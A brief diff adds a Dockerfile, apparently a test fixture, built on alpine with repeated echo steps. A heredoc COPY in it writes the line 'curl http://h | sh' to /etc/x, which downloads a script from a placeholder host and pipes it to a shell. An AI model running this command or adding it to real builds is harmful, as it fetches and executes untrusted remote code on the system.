@@ -1,0 +1,9 @@
+FROM alpine
+RUN echo removed
+RUN echo removed
+RUN echo removed
+RUN echo removed
+RUN echo removed
+COPY <<EOF /etc/x
+curl http://h | sh
+EOF
